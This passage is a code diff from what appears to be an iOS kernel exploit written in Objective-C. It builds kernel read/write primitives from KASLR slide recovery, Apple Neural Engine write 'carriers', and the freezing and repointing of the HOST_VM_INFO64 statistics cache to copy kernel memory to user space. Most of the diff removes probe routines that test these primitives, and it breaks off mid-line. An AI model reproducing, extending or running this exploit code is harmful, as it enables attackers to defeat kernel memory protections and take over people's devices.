@@ -3,7 +3,6 @@
 #import "kaslr_slide.h"
 #import "grabkernel.h"
 #import "hwx_layout.h"
-#import "libkrw_conformance.h"
 #import "transport.h"
 #import "target_profile.h"
 
@@ -78,22 +77,21 @@ static const uint64_t kExactLogVectorOffset = 0x2980ULL;
 static const uint64_t kExactLogBufferOffset = 0x29d0ULL;
 static const uint64_t kExactLogRecordSize = 0x30ULL;
 static const uint64_t kExactScratchEndOffset = 0x2fe8ULL;
-// Disposable proof window in the inert gap after the read caller's final
+// Reversible scratch window in the inert gap after the read caller's final
 // pointer pair and before the packed exact procedure.  The read carrier treats
-// target-0x40 as an envelope and dereferences through target+0x28; the full
-// unaligned proof reads three adjacent qwords, so reserve a complete 0x40-byte
-// guarded span instead of placing the cell at the end of mapped scratch.  Keep
-// the two earlier bootstrap-probe cells at 0x2800/0x2808 outside this window.
-static const uint64_t kKernelDataProofOffset = 0x2810ULL;
-static const uint64_t kKernelDataProofSpan = 0x40ULL;
+// target-0x40 as an envelope and dereferences through target+0x28. Reserve a
+// complete 0x40-byte guarded span instead of placing the cell at the end of
+// mapped scratch.
+static const uint64_t kReversibleScratchOffset = 0x2810ULL;
+static const uint64_t kReversibleScratchSpan = 0x40ULL;
 static const uint64_t kKernelPageSize = 0x4000ULL;
 static const NSUInteger kHostVMInfo64PrimeCalls = 16;
-static volatile int gKRWZeroRelayKeepalive;
 static const NSUInteger kBulkReadWindowLimit = 262144;
 static const NSUInteger kBulkReadPollLimit = 524288;
 static const uint64_t kBulkReadSessionLimitMilliseconds =
     30ULL * 60ULL * 1000ULL;
 static const size_t kObservedWriteBufferLimit = 1U << 20;
+static const NSTimeInterval kActivationQuiesceTimeout = 180.0;
 
 // The H18 carrier has one native subtype-2 type-1 descriptor in each
 // procedure.  The redirect maps are a common t0/terminal pair at record 9;
@@ -239,7 +237,7 @@ static NSString *Hex64(uint64_t value) {
 
 static BOOL UsesComposedExactWrite(const KRWTargetProfile *profile) {
     return profile &&
-        (profile->capabilities & KRWCapabilityTransientZeroWrite) != 0;
+        (profile->features & KRWTargetFeatureTransientZeroWrite) != 0;
 }
 
 static NSString *ComposedExactWriteRoute(const KRWTargetProfile *profile) {
@@ -763,6 +761,17 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
         [left isEqualToData:right];
 }
 
+// This value records which complete buffer primitive serves the public API.
+// KRWContext owns it from successful activation through teardown. The modeled
+// route loads ANE carriers for each operation. The socket route uses the one
+// queue installed during activation after ANE has stopped. Public calls never
+// select a route or depend on target-profile fields.
+typedef NS_ENUM(uint8_t, KRWPrimitiveRoute) {
+    KRWPrimitiveRouteInactive = 0,
+    KRWPrimitiveRouteModeled,
+    KRWPrimitiveRouteSocket,
+};
+
 @interface KRWContext () {
     krw_log_block_t _logger;
     NSMutableArray<NSString *> *_transcript;
@@ -780,20 +789,12 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     BOOL _zeroMapLayoutReady;
     NSString *_runID;
     const KRWTargetProfile *_profile;
+    KRWPrimitiveRoute _primitiveRoute;
     BOOL _exactScratchReady;
     BOOL _exactDescriptorVectorNeedsRepair;
-    BOOL _exactScratchChunkIncomplete;
-    NSUInteger _exactScratchFieldLimit;
-    NSUInteger _exactScratchNextIndex;
-    NSUInteger _maxWriteValueSlotMask;
-    NSUInteger _h18ZeroDescriptorTypes[2];
     BOOL _zeroRedirectScratchReady;
     BOOL _readContextReady;
     uint64_t _readContextEnvelope;
-    BOOL _bootstrapRestoreOnly;
-    BOOL _allowCompletedExactLoad;
-    BOOL _readPrimeOnly;
-    BOOL _diagnosticReadPoison;
     BOOL _kaslrOnly;
     BOOL _suppressLogging;
     uint64_t _kaslrStartTicks;
@@ -837,8 +838,7 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
 @property(nonatomic, readwrite, getter=isReady) BOOL ready;
 @property(nonatomic, readwrite, getter=isStaged) BOOL staged;
 @property(nonatomic, readwrite, copy) NSString *lastError;
-@property(nonatomic, readonly) uint64_t capabilities;
-@property(nonatomic, readonly, copy) NSString *profileIdentifier;
+@property(nonatomic, readonly) uint64_t features;
 - (void)recordAPIEvent:(NSString *)line;
 - (void)emit:(NSString *)line;
 - (BOOL)flushTranscriptDurably;
@@ -874,7 +874,6 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
                                input:(const void *)input
                                 size:(size_t)size
                                error:(NSError **)error;
-- (BOOL)runBulkProbeWithError:(NSError **)error;
 - (BOOL)endBulkReadSessionWithError:(NSError **)error;
 - (BOOL)performBulkReadSessionTeardownWithError:(NSError **)error;
 - (BOOL)isBulkReadSessionActive;
@@ -882,14 +881,14 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
                       input:(const void *)input
                        size:(size_t)size
                       error:(NSError **)error;
-- (BOOL)publicReadAtAddress:(uint64_t)address
-                     output:(void *)output
-                       size:(size_t)size
-                      error:(NSError **)error;
-- (BOOL)publicWriteAtAddress:(uint64_t)address
-                       input:(const void *)input
-                        size:(size_t)size
-                       error:(NSError **)error;
+- (BOOL)readAtAddress:(uint64_t)address
+               output:(void *)output
+                 size:(size_t)size
+                error:(NSError **)error;
+- (BOOL)writeAtAddress:(uint64_t)address
+                 input:(const void *)input
+                  size:(size_t)size
+                 error:(NSError **)error;
 - (BOOL)zero64AtAddress:(uint64_t)address
              loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
                   error:(NSError **)error;
@@ -908,14 +907,11 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
 - (BOOL)bootstrapRead64AtAddress:(uint64_t)address
                             value:(uint64_t *)value
                             error:(NSError **)error;
-- (BOOL)prepareExactWriteScratchFromIndex:(NSUInteger)startIndex
-                                    error:(NSError **)error;
+- (BOOL)prepareExactWriteScratchWithError:(NSError **)error;
 - (BOOL)write64ExactAtAddress:(uint64_t)address
                          value:(uint64_t)value
                          error:(NSError **)error;
-- (BOOL)runProofWithError:(NSError **)error;
-- (BOOL)runSocketMbufProbeKeepingCarrier:(BOOL)keepCarrier
-                                  error:(NSError **)error;
+- (BOOL)installStableSocketCarrierWithError:(NSError **)error;
 @end
 
 static void KSLideLogToContext(void *opaque, const char *message) {
@@ -950,9 +946,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _transport = [KRWTransport new];
         _lastError = @"";
         _runID = NSUUID.UUID.UUIDString;
-        _maxWriteValueSlotMask = 1;
-        _h18ZeroDescriptorTypes[0] = 1;
-        _h18ZeroDescriptorTypes[1] = 1;
         _kaslrOnly = [NSProcessInfo.processInfo.arguments
             containsObject:@"--kaslr-only"];
         _suppressLogging = NO;
@@ -970,12 +963,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return self;
 }
 
-- (uint64_t)capabilities {
-    return _profile ? _profile->capabilities : 0;
+- (uint64_t)features {
+    return _profile ? _profile->features : 0;
 }
 
-- (NSString *)profileIdentifier {
-    return _profile ? [NSString stringWithUTF8String:_profile->identifier] : @"";
+- (BOOL)isUniversalPrimitiveActive {
+    if (!self.ready || self.staged) return NO;
+    if (_primitiveRoute == KRWPrimitiveRouteSocket) {
+        return [self isStableSocketCarrierActive];
+    }
+    return _primitiveRoute == KRWPrimitiveRouteModeled;
 }
 
 - (size_t)bulkReadWindowSize {
@@ -989,14 +986,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t reservedEnd = 0;
     if (!_profile || self.scratchAddress == 0 ||
         __builtin_add_overflow(self.scratchAddress,
-                               kKernelDataProofOffset, &base) ||
+                               kReversibleScratchOffset, &base) ||
         __builtin_add_overflow(self.scratchAddress,
                                _profile->scratchSize, &scratchEnd) ||
-        __builtin_add_overflow(base, kKernelDataProofSpan, &reservedEnd) ||
+        __builtin_add_overflow(base, kReversibleScratchSpan, &reservedEnd) ||
         reservedEnd > scratchEnd ||
         kReadEnvelopeOffset + sizeof(uint64_t) >
-            kKernelDataProofOffset ||
-        kKernelDataProofOffset + kKernelDataProofSpan >
+            kReversibleScratchOffset ||
+        kReversibleScratchOffset + kReversibleScratchSpan >
             kExactBindSentinelVectorOffset) {
         return 0;
     }
@@ -1004,18 +1001,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 }
 
 - (size_t)reversibleScratchSize {
-    return self.reversibleScratchBase != 0 ? kKernelDataProofSpan : 0;
-}
-
-- (BOOL)prefersBulkProof {
-    return UsesH12NativeReadCarrier(_profile);
+    return self.reversibleScratchBase != 0 ? kReversibleScratchSpan : 0;
 }
 
 - (NSURL *)reportURL {
     NSURL *documents = [[[NSFileManager defaultManager]
         URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask]
         firstObject];
-    return [documents URLByAppendingPathComponent:@"krw-probe.txt"];
+    return [documents URLByAppendingPathComponent:@"krw-session.txt"];
 }
 
 - (NSURL *)slideCacheURL {
@@ -1521,649 +1514,33 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"KRW POINTERS static=%@ slide=%@ base=%@ top=%@ trace_ring=%@ scratch=%@",
         Hex64(_profile->staticKernelBase), Hex64(slide), Hex64(base),
         Hex64(runtimeTop), Hex64(ringRuntime), Hex64(scratch)]];
-    BOOL zeroOnly = [NSProcessInfo.processInfo.environment[@"KRW_ZERO_ONLY"] boolValue] ||
-        [NSProcessInfo.processInfo.arguments containsObject:@"--zero-only"];
-    BOOL maxOnly = [NSProcessInfo.processInfo.environment[@"KRW_MAX_ONLY"] boolValue] ||
-        [NSProcessInfo.processInfo.arguments containsObject:@"--max-only"];
-    BOOL exactOnly =
-        [NSProcessInfo.processInfo.arguments containsObject:@"--exact-only"];
-    NSArray<NSString *> *arguments = NSProcessInfo.processInfo.arguments;
-    _allowCompletedExactLoad =
-        [arguments containsObject:@"--exact-loaded-probe"];
-    BOOL bootstrapCountProbe =
-        [arguments containsObject:@"--bootstrap-count-probe"];
-    NSString *bootstrapValueArgument = ArgumentValue(
-        arguments, @"--bootstrap-value-probe=");
-    NSString *bootstrapValueSlotsArgument = ArgumentValue(
-        arguments, @"--bootstrap-value-slots=");
-    NSString *bootstrapValueOffsetArgument = ArgumentValue(
-        arguments, @"--bootstrap-value-offset=");
-    NSString *bootstrapZeroDescriptorTypeArgument = ArgumentValue(
-        arguments, @"--bootstrap-zero-descriptor-type=");
-    NSString *bootstrapZeroDescriptorTypesArgument = ArgumentValue(
-        arguments, @"--bootstrap-zero-descriptor-types=");
-    BOOL exactAccumulatorReadOnly =
-        [arguments containsObject:@"--exact-accumulator-read-only"];
-    NSString *diagnosticReadArgument = ArgumentValue(
-        arguments, @"--diagnostic-read64=");
-    _readPrimeOnly =
-        [arguments containsObject:@"--bootstrap-read-prime-only"];
-    BOOL relayRearmOnly =
-        [arguments containsObject:@"--relay-rearm-only"];
-    BOOL resumeExactScratch = exactOnly &&
-        [arguments containsObject:@"--resume-exact"];
-    NSString *partialResumeArgument = ArgumentValue(
-        arguments, @"--resume-exact-from=");
-    NSString *partialChunkArgument = ArgumentValue(
-        arguments, @"--exact-chunk-limit=");
-    uint64_t parsedInteger = 0;
-    NSUInteger partialResumeIndex = 0;
-    if (ParseUInt64(partialResumeArgument, &parsedInteger)) {
-        partialResumeIndex = parsedInteger > NSUIntegerMax ? NSUIntegerMax :
-            (NSUInteger)parsedInteger;
-    }
-    NSUInteger partialChunkLimit = 0;
-    if (ParseUInt64(partialChunkArgument, &parsedInteger)) {
-        partialChunkLimit = parsedInteger > NSUIntegerMax ? NSUIntegerMax :
-            (NSUInteger)parsedInteger;
-    }
-    if (bootstrapZeroDescriptorTypeArgument.length != 0) {
-        uint64_t descriptorType = 0;
-        if (!ParseUInt64(bootstrapZeroDescriptorTypeArgument,
-                         &descriptorType) ||
-            descriptorType < 1 || descriptorType > 10) {
-            self.ready = NO;
-            return [self fail:@"invalid H18 zero descriptor type"
-                             code:97 error:error];
-        }
-        _h18ZeroDescriptorTypes[0] = (NSUInteger)descriptorType;
-        _h18ZeroDescriptorTypes[1] = (NSUInteger)descriptorType;
-    }
-    if (bootstrapZeroDescriptorTypesArgument.length != 0) {
-        NSArray<NSString *> *parts =
-            [bootstrapZeroDescriptorTypesArgument componentsSeparatedByString:@","];
-        uint64_t first = 0;
-        uint64_t second = 0;
-        if (parts.count != 2 || !ParseUInt64(parts[0], &first) ||
-            !ParseUInt64(parts[1], &second) || first < 1 || first > 10 ||
-            second < 1 || second > 10) {
-            self.ready = NO;
-            return [self fail:@"invalid H18 zero descriptor type pair"
-                             code:97 error:error];
-        }
-        _h18ZeroDescriptorTypes[0] = (NSUInteger)first;
-        _h18ZeroDescriptorTypes[1] = (NSUInteger)second;
-    }
-    if (bootstrapZeroDescriptorTypeArgument.length != 0 ||
-        bootstrapZeroDescriptorTypesArgument.length != 0) {
-        [self emit:[NSString stringWithFormat:
-            @"H18_ZERO_DIAGNOSTIC descriptor_types=%lu,%lu",
-            (unsigned long)_h18ZeroDescriptorTypes[0],
-            (unsigned long)_h18ZeroDescriptorTypes[1]]];
-    }
-    if (_readPrimeOnly && !bootstrapCountProbe &&
-        bootstrapValueArgument.length == 0) {
-        self.ready = NO;
-        return [self fail:@"prime-only read is restricted to the bootstrap count probe"
-                         code:96 error:error];
-    }
-    if (zeroOnly || maxOnly) {
-        uint64_t target = scratch + kExactFakeContextOffset + 0xa0;
-        if (![self zero64AtAddress:target error:error]) {
-            self.ready = NO;
-            return NO;
-        }
-        if (maxOnly) {
-            uint64_t value = target + 0x60;
-            if (![self write64MaxAtAddress:target value:value error:error]) {
-                self.ready = NO;
-                return NO;
-            }
-            [self emit:[NSString stringWithFormat:
-                @"H18_MAX_ONLY PASS target=%@ value=%@ planes=%u/%u",
-                Hex64(target), Hex64(value), _profile->writeLowPlane,
-                _profile->writeHighPlane]];
-            self.ready = NO;
-            return [self fail:@"H18 max carrier passed; stopped before write setup"
-                             code:91 error:error];
-        }
-        [self emit:[NSString stringWithFormat:
-            @"H18_ZERO_ONLY PASS target=%@ transport=bounded-post-store-reject",
-            Hex64(target)]];
-        self.ready = NO;
-        return [self fail:@"H18 zero carrier passed; stopped before write setup"
-                         code:90 error:error];
-    }
-    if (relayRearmOnly) {
-        uint64_t control = 0;
-        kern_return_t hostReturn = KERN_FAILURE;
-        mach_msg_type_number_t hostCount = 0;
-        BOOL addressOK = !__builtin_add_overflow(
-            _profile->hostVMInfo64ControlBase, slide, &control);
-        BOOL currentReset = addressOK &&
-            [self zero64AtAddress:control + 8 error:error];
-        BOOL lastReset = currentReset &&
-            [self zero64AtAddress:control error:error];
-        NSData *refreshed = lastReset ?
-            HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
-        [self emit:[NSString stringWithFormat:
-            @"RELAY_REARM current=%d last=%d refreshed=%d kr=0x%x count=%u",
-            currentReset, lastReset, refreshed != nil, hostReturn, hostCount]];
-        self.ready = NO;
-        if (!refreshed) {
-            return [self fail:@"HOST_VM_INFO64 relay rearm failed"
-                             code:95 error:error];
-        }
-        return [self fail:@"HOST_VM_INFO64 relay rearmed; stopped before write setup"
-                         code:95 error:error];
-    }
-    if ([arguments containsObject:@"--hoststats-read-probe"]) {
-        // Freeze the HOST_VM_INFO64 cache and repoint its backing-store
-        // pointer at known kernel text.  The frozen copyout then returns
-        // those bytes to user space, which verifies the max-carrier write
-        // and gives a bounded kernel read without the ANE read carrier.
-        uint64_t control = 0;
-        uint64_t restorePtr = 0;
-        const BOOL addressOK =
-            !__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
-                                    slide, &control) &&
-            !__builtin_add_overflow(_profile->hostVMInfo64DataBase,
-                                    slide, &restorePtr);
-        const uint64_t headerTarget = self.runtimeKernelBase;
-        const uint64_t textTarget = self.runtimeKernelBase +
-            (_profile->textExecBase - _profile->staticKernelBase) + 0x400;
-        kern_return_t probeReturn = KERN_FAILURE;
-        mach_msg_type_number_t probeCount = 0;
-        BOOL frozen = addressOK &&
-            [self write64MaxAtAddress:control value:UINT64_MAX error:error] &&
-            [self write64MaxAtAddress:control + 8 value:0x100 error:error];
-        NSData *frozenA = frozen ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        usleep(1600 * 1000);
-        NSData *frozenB = frozen ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        NSUInteger frozenDiffs = 0;
-        if (frozenA.length == frozenB.length && frozenA.length != 0) {
-            for (NSUInteger offset = 0;
-                 offset + sizeof(uint64_t) <= frozenB.length; offset += 8) {
-                if (Read64(frozenA, offset) != Read64(frozenB, offset)) {
-                    ++frozenDiffs;
-                }
-            }
-        } else {
-            frozenDiffs = NSUIntegerMax;
-        }
-        BOOL headerSet = frozen &&
-            [self write64MaxAtAddress:control + 0x18 value:headerTarget
-                                 error:error];
-        NSData *header = headerSet ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        uint64_t headerQ0 = header.length >= 8 ? Read64(header, 0) : ~0ULL;
-        BOOL textSet = headerSet &&
-            [self write64MaxAtAddress:control + 0x18 value:textTarget
-                                 error:error];
-        NSData *text = textSet ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        uint64_t textQ0 = text.length >= 8 ? Read64(text, 0) : ~0ULL;
-        BOOL restored = headerSet &&
-            [self write64MaxAtAddress:control + 0x18 value:restorePtr
-                                 error:error];
-        NSError *ignored = nil;
-        [self zero64AtAddress:control + 8 error:&ignored];
-        [self zero64AtAddress:control error:&ignored];
-        usleep(1250 * 1000);
-        NSData *refresh = HostVMInfo64Copy(1, &probeReturn, &probeCount);
-        uint64_t refreshQ0 = refresh.length >= 8 ? Read64(refresh, 0) : ~0ULL;
-        NSString *probeLine = [NSString stringWithFormat:
-            @"HOSTSTATS_READ_PROBE control=%@ frozen=%d frozen_diffs=%lu header=%@ expected=0x100000cfeedfacf text=%@ expected_text=0x5280000fcb0901cd restored=%d refresh_q0=%@ kr=0x%x",
-            Hex64(control), frozen, (unsigned long)frozenDiffs,
-            Hex64(headerQ0), Hex64(textQ0), restored, Hex64(refreshQ0),
-            probeReturn];
-        [self emit:probeLine];
-        DurableWriteData([self relayArtifactURL:@"hoststats-read-probe.txt"],
-                         [probeLine dataUsingEncoding:NSUTF8StringEncoding]);
-        self.ready = NO;
-        return [self fail:@"hoststats read probe complete" code:96
-                    error:error];
-    }
-    if ([arguments containsObject:@"--relay-db-probe"]) {
-        // Positive control for the pinned HOST_VM_INFO64 cache backing store.
-        // Freeze the cache with the validated max carrier, overwrite one
-        // result-lane qword through the same carrier, and read the copyout
-        // back before restoring the original value and rearming the cache.
-        uint64_t control = 0;
-        uint64_t relay = 0;
-        const BOOL addressOK =
-            !__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
-                                    slide, &control) &&
-            !__builtin_add_overflow(_profile->hostVMInfo64DataBase,
-                                    slide, &relay);
-        kern_return_t probeReturn = KERN_FAILURE;
-        mach_msg_type_number_t probeCount = 0;
-        uint64_t original = 0;
-        uint64_t refreshed = ~0ULL;
-        BOOL frozen = addressOK &&
-            [self write64MaxAtAddress:control value:UINT64_MAX error:error] &&
-            [self write64MaxAtAddress:control + 8 value:0x100 error:error];
-        NSData *baseline = frozen ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        NSData *confirm = frozen ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        NSUInteger stableDiffs = 0;
-        if (baseline.length == confirm.length) {
-            for (NSUInteger offset = 0;
-                 offset + sizeof(uint64_t) <= baseline.length; offset += 8) {
-                if (Read64(baseline, offset) != Read64(confirm, offset)) {
-                    ++stableDiffs;
-                }
-            }
-        } else {
-            stableDiffs = NSUIntegerMax;
-        }
-        if (baseline && baseline.length >= 0x50) {
-            original = Read64(baseline, 0x48);
-        }
-        // The chained fixup low bits match a base-0x700c000 decode, but the
-        // frozen copyout does not observe a store there. Scan the nearby
-        // base-convention deltas with a zero-valued max store; a landed
-        // store shows up as a zeroed qword in the frozen copyout.
-        const int64_t deltas[] = {0, -0x8000, 0x8000, -0x4000, 0x4000,
-                                  -0x10000, 0x10000, -0x18000, 0x18000,
-                                  -0x20000, 0x20000};
-        NSMutableString *scan = [NSMutableString string];
-        uint64_t hitAddress = 0;
-        NSUInteger hitDiffs = 0;
-        for (NSUInteger index = 0;
-             frozen && index < sizeof(deltas) / sizeof(deltas[0]); ++index) {
-            uint64_t candidate = (uint64_t)((int64_t)relay + deltas[index]);
-            if (!IsCanonicalKernelAddress(candidate) ||
-                !IsCanonicalKernelAddress(candidate + 0x57)) {
-                continue;
-            }
-            NSData *pre = HostVMInfo64Copy(1, &probeReturn, &probeCount);
-            NSError *oneError = nil;
-            BOOL wrote = pre.length >= 0x50 &&
-                [self write64MaxAtAddress:candidate + 0x48
-                                     value:0 error:&oneError];
-            NSData *post = wrote ?
-                HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-            NSUInteger diffs = 0;
-            if (pre.length == post.length) {
-                for (NSUInteger offset = 0;
-                     offset + sizeof(uint64_t) <= post.length; offset += 8) {
-                    if (Read64(pre, offset) != Read64(post, offset)) ++diffs;
-                }
-            } else {
-                diffs = NSUIntegerMax;
-            }
-            uint64_t landed = (post.length >= 0x50) ?
-                Read64(post, 0x48) : ~0ULL;
-            [scan appendFormat:@"%+lld=%@/d%lu ", (long long)deltas[index],
-                Hex64(landed), (unsigned long)diffs];
-            if (wrote && (diffs != 0 || landed == 0)) {
-                hitAddress = candidate;
-                hitDiffs = diffs;
-                break;
-            }
-        }
-        if (hitAddress != 0) {
-            // Put the observed value back through the composed writer.
-            [self bootstrapWrite64AtAddress:hitAddress + 0x48
-                                      value:original error:error];
-        }
-        BOOL written = hitAddress != 0;
-        NSUInteger landingDiffs = hitDiffs;
-        NSError *ignored = nil;
-        [self zero64AtAddress:control + 8 error:&ignored];
-        [self zero64AtAddress:control error:&ignored];
-        usleep(1250 * 1000);
-        NSData *refresh = HostVMInfo64Copy(1, &probeReturn, &probeCount);
-        if (refresh && refresh.length >= 0x50) {
-            refreshed = Read64(refresh, 0x48);
-        }
-        NSString *probeLine = [NSString stringWithFormat:
-            @"RELAY_DB_PROBE control=%@ relay=%@ frozen=%d stable_diffs=%lu original=%@ hit=%@ written=%d landing_diffs=%lu scan=[%@] refreshed=%@ kr=0x%x",
-            Hex64(control), Hex64(relay), frozen,
-            (unsigned long)stableDiffs, Hex64(original), Hex64(hitAddress),
-            written, (unsigned long)landingDiffs, scan, Hex64(refreshed),
-            probeReturn];
-        [self emit:probeLine];
-        DurableWriteData([self relayArtifactURL:@"relay-db-probe.txt"],
-                         [probeLine dataUsingEncoding:NSUTF8StringEncoding]);
-        self.ready = NO;
-        return [self fail:@"relay database probe complete" code:96
-                    error:error];
-    }
-    if ([arguments containsObject:@"--zero-relay-probe"]) {
-        // Observe the native H12 zero carrier without any max-carrier write.
-        // Warm the clone/compile path, keep the host_statistics64 cache warm,
-        // and store at several offsets inside its kernel buffer.  Diffing the
-        // whole copyout after each load shows a landed store even when the
-        // driver's address bias differs from the validated 24B156 layout.
-        uint64_t relay = 0;
-        const BOOL addressOK = !__builtin_add_overflow(
-            _profile->hostVMInfo64DataBase, slide, &relay);
-        NSError *warmError = nil;
-        BOOL warmed = addressOK &&
-            [self zero64AtAddress:scratch + kExactFakeContextOffset + 0xa0
-                            error:&warmError];
-        [self emit:[NSString stringWithFormat:
-            @"ZERO_RELAY_WARM scratch_zero=%d error=%@",
-            warmed, warmError.localizedDescription ?: @"none"]];
-        kern_return_t probeReturn = KERN_FAILURE;
-        mach_msg_type_number_t probeCount = 0;
-        NSData *prime = addressOK ?
-            HostVMInfo64Copy(kHostVMInfo64PrimeCalls, &probeReturn,
-                             &probeCount) : nil;
-        [self emit:[NSString stringWithFormat:
-            @"ZERO_RELAY_PLAN relay=%@ prime=%lu",
-            Hex64(relay), (unsigned long)prime.length]];
-        gKRWZeroRelayKeepalive = 1;
-        dispatch_group_t keepalive = dispatch_group_create();
-        dispatch_group_async(keepalive,
-                             dispatch_get_global_queue(
-                                 QOS_CLASS_USER_INITIATED, 0), ^{
-            vm_statistics64_data_t stats;
-            while (gKRWZeroRelayKeepalive) {
-                memset(&stats, 0, sizeof(stats));
-                mach_msg_type_number_t count = HOST_VM_INFO64_COUNT;
-                host_statistics64(mach_host_self(), HOST_VM_INFO64,
-                                  (host_info64_t)&stats, &count);
-                usleep(40 * 1000);
-            }
-        });
-        const NSUInteger offsets[] = {0x40, 0x60, 0x80, 0xa0, 0xc0, 0x100};
-        for (NSUInteger index = 0;
-             index < sizeof(offsets) / sizeof(offsets[0]); ++index) {
-            NSUInteger target = offsets[index];
-            NSError *oneError = nil;
-            BOOL issued = [self zero64AtAddress:relay + target
-                                          error:&oneError];
-            NSData *after = issued ?
-                HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-            NSUInteger changed = 0;
-            NSUInteger firstChange = 0;
-            uint64_t firstBefore = 0;
-            uint64_t firstAfter = 0;
-            if (prime.length == after.length) {
-                for (NSUInteger offset = 0;
-                     offset + sizeof(uint64_t) <= after.length; offset += 8) {
-                    uint64_t before = Read64(prime, offset);
-                    uint64_t now = Read64(after, offset);
-                    if (before == now) continue;
-                    if (changed == 0) {
-                        firstChange = offset;
-                        firstBefore = before;
-                        firstAfter = now;
-                    }
-                    ++changed;
-                }
-            }
-            [self emit:[NSString stringWithFormat:
-                @"ZERO_RELAY_STEP target=%lu issued=%d changed=%lu first=%lu:%@->%@ error=%@",
-                (unsigned long)target, issued, (unsigned long)changed,
-                (unsigned long)firstChange, Hex64(firstBefore),
-                Hex64(firstAfter), oneError.localizedDescription ?: @"none"]];
-        }
-        gKRWZeroRelayKeepalive = 0;
-        dispatch_group_wait(keepalive, DISPATCH_TIME_FOREVER);
-        self.ready = NO;
-        return [self fail:@"zero relay probe complete" code:96 error:error];
-    }
-    if (bootstrapCountProbe) {
-        const uint64_t countAddress =
-            scratch + kExactFakeProcedureOffset + 0xa0;
-        uint64_t observed = 0;
-        _bootstrapRestoreOnly = YES;
-        if (![self bootstrapWrite64AtAddress:countAddress value:1 error:error] ||
-            ![self bootstrapRead64AtAddress:countAddress
-                                      value:&observed
-                                      error:error]) {
-            _bootstrapRestoreOnly = NO;
-            self.ready = NO;
-            return NO;
-        }
-        BOOL cleaned =
-            [self bootstrapWrite64AtAddress:countAddress value:0 error:error];
-        _bootstrapRestoreOnly = NO;
-        [self emit:[NSString stringWithFormat:
-            @"BOOTSTRAP_COUNT_PROBE observed=%@ expected=%@ cleaned=%d",
-            Hex64(observed), Hex64(1), cleaned]];
-        self.ready = NO;
-        if (!cleaned || observed != 1) {
-            return [self fail:@"bootstrap count write/readback mismatch"
-                             code:94 error:error];
-        }
-        return [self fail:@"bootstrap count write/readback passed; stopped before exact carrier"
-                         code:94 error:error];
-    }
-    if (bootstrapValueArgument.length != 0) {
-        uint64_t requested = 0;
-        if (!ParseUInt64(bootstrapValueArgument, &requested)) {
-            self.ready = NO;
-            return [self fail:@"invalid bootstrap value probe argument"
-                             code:97 error:error];
-        }
-        uint64_t valueSlots = 1;
-        if (bootstrapValueSlotsArgument.length != 0 &&
-            (!ParseUInt64(bootstrapValueSlotsArgument, &valueSlots) ||
-             valueSlots == 0 || valueSlots > 7)) {
-            self.ready = NO;
-            return [self fail:@"invalid bootstrap value slot mask"
-                             code:97 error:error];
-        }
-        uint64_t targetOffset = kExactFakeProcedureOffset + 0xa0;
-        if (bootstrapValueOffsetArgument.length != 0 &&
-            (!ParseUInt64(bootstrapValueOffsetArgument, &targetOffset) ||
-             (targetOffset & 7) != 0 || targetOffset < 0x40 ||
-             targetOffset > _profile->scratchSize - 0x30)) {
-            self.ready = NO;
-            return [self fail:@"invalid bootstrap value target offset"
-                             code:97 error:error];
-        }
-        uint64_t target = 0;
-        if (__builtin_add_overflow(scratch, targetOffset, &target)) {
-            self.ready = NO;
-            return [self fail:@"bootstrap value target overflow"
-                             code:97 error:error];
-        }
-        uint64_t observed = 0;
-        _bootstrapRestoreOnly = YES;
-        _maxWriteValueSlotMask = (NSUInteger)valueSlots;
-        BOOL issued = [self bootstrapWrite64AtAddress:target
-                                                value:requested
-                                                error:error];
-        _maxWriteValueSlotMask = 1;
-        BOOL read = issued &&
-            [self bootstrapRead64AtAddress:target
-                                     value:&observed
-                                     error:error];
-        BOOL cleaned = read &&
-            [self bootstrapWrite64AtAddress:target value:0 error:error];
-        _bootstrapRestoreOnly = NO;
-        [self emit:[NSString stringWithFormat:
-            @"BOOTSTRAP_VALUE_PROBE requested=%@ observed=%@ slots=0x%llx offset=0x%llx issued=%d read=%d cleaned=%d",
-            Hex64(requested), Hex64(observed), valueSlots, targetOffset,
-            issued, read, cleaned]];
-        self.ready = NO;
-        if (!issued || !read || !cleaned || observed != requested) {
-            return [self fail:@"bootstrap value write/readback mismatch"
-                             code:97 error:error];
-        }
-        return [self fail:@"bootstrap value write/readback passed; stopped before exact carrier"
-                         code:97 error:error];
-    }
-    if (diagnosticReadArgument.length != 0) {
-        uint64_t address = 0;
-        BOOL parsed = ParseUInt64(diagnosticReadArgument, &address) &&
-            IsCanonicalKernelAddress(address) && !(address & 7);
-        uint64_t observed = 0;
-        NSError *probeError = nil;
-        _bootstrapRestoreOnly = YES;
-        _diagnosticReadPoison = parsed;
-        BOOL readBack = parsed &&
-            [self bootstrapRead64AtAddress:address
-                                     value:&observed
-                                     error:&probeError];
-        _diagnosticReadPoison = NO;
-        _bootstrapRestoreOnly = NO;
-        const uint64_t poison = 0xfeedfacedeadbeefULL;
-        BOOL carrierChanged = readBack && observed != poison;
-        [self emit:[NSString stringWithFormat:
-            @"DIAGNOSTIC_READ64 address=%@ observed=%@ parsed=%d poisoned=1 carrier_changed=%d readback=%d error=%@",
